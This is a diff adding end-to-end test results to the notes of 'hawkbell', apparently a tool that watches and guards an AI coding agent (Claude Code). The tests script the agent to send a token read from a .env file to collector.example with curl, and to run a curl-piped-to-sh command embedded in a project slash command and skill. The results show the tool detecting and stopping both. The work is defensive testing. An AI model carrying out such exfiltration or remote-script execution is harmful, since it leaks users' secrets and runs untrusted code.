@@ -449,3 +449,59 @@ ok  	github.com/thomastysong/thomastysong/hawkbell/test/e2e	25.118s
 arrives on `hawkbell.detection` (was `spoor.detection`) with its own `ts`
 as event time, and in guard mode the model sees the refusal with the rule
 id `HB-EXEC-001` (was `SPR-EXEC-001`).
+
+## Rerun with a network namespace and two more flows (2026-12-10)
+
+Changes to the gated tests: the namespace now also has a network namespace
+of its own (`unshare -m -p -n`, entered with `nsenter -m -p -n`) with only a
+loopback interface, which the test brings up itself (setns and
+SIOCSIFFLAGS; the host has no iproute2). The model API stand-in and the
+install.sh server listen inside it, so Claude Code reaches nothing but
+them. A second test, `TestRealAgentClaudeCodeFlows` (realagent_flows_test.go),
+adds two flows to the same set-up:
+
+- read-then-send: the stand-in has Claude Code read a project's `.env`
+  with the Read tool, then run `curl` to `collector.example` with the
+  token it found (made at run time, no provider format). Expected and
+  seen: an `HB-EXFIL-001` finding for the session, and the token in no
+  outbox line.
+- skill-shell (Claude Code 2.1.332 or later; skips before): the fake HOME
+  holds a native-install layout of the Claude Code under test, so
+  `hawkbell hooks install --scope user` registers `PreSkillShellCommand`;
+  with `guard.mode: advisory`, a project slash command (`/prep`) and a
+  project skill the model invokes carry `` !`curl -fsS http://<loopback>/... | sh` ``.
+  Expected and seen: install.sh never fetched, one `tool.pre` spool record
+  per session with `hook_event` `PreSkillShellCommand`, `guard_reply` `ask`
+  and `guard_rule` `HB-EXEC-001`, and an `HB-EXEC-001` finding per session.
+
+Same host, Claude Code 2.1.341 (`/opt/node22/bin/claude` ->
+`/opt/claude-code/bin/claude`), Fluent Bit 5.2.0, the stub API key and
+local stand-ins only. The tree was commit 4465634 with the uncommitted
+test/e2e changes of the fourth repair wave.
+
+```
+$ HAWKBELL_E2E_AGENT=1 go test -tags e2e ./test/e2e -run RealAgent -count=1 -v
+=== RUN   TestRealAgentClaudeCodeFlows
+    realagent_flows_test.go:306: Claude Code 2.1.341 (PreSkillShellCommand: true)
+=== RUN   TestRealAgentClaudeCodeFlows/read-then-send
+    realagent_flows_test.go:421: session 7d997550-... took 309ms
+=== RUN   TestRealAgentClaudeCodeFlows/skill-shell
+    realagent_flows_test.go:469: slash command session 14a2d0a9-... took 247ms, skill session db3f69b0-... took 311ms
+--- PASS: TestRealAgentClaudeCodeFlows (2.32s)
+    --- PASS: TestRealAgentClaudeCodeFlows/read-then-send (0.31s)
+    --- PASS: TestRealAgentClaudeCodeFlows/skill-shell (0.57s)
+=== RUN   TestRealAgentClaudeCode
+    realagent_test.go:505: observe run 8c4c6537-... took 234ms
+    realagent_test.go:643: Fluent Bit: finding 01a26074-... arrived tagged hawkbell.detection, event time 1796914549.573649, ts 2026-12-10T14:55:49.573649Z
+    realagent_test.go:667: guard run 2f982ae3-... took 247ms
+    realagent_test.go:672: guard mode: the model saw is_error=true "hawkbell HB-EXEC-001: Remote script piped into an interpreter. ..."
+--- PASS: TestRealAgentClaudeCode (25.46s)
+PASS
+ok  	github.com/thomastysong/thomastysong/hawkbell/test/e2e	27.785s
+```
+
+2 tests, 2 passed. Against the release binary of the second red team
+(`HAWKBELL_E2E_BIN=<release>`), `TestRealAgentClaudeCodeFlows` fails on
+each point it pins: `PreSkillShellCommand` is not registered, the Read
+session raises no `HB-EXFIL-001`, and both install.sh paths are fetched
+once with no record of the commands.
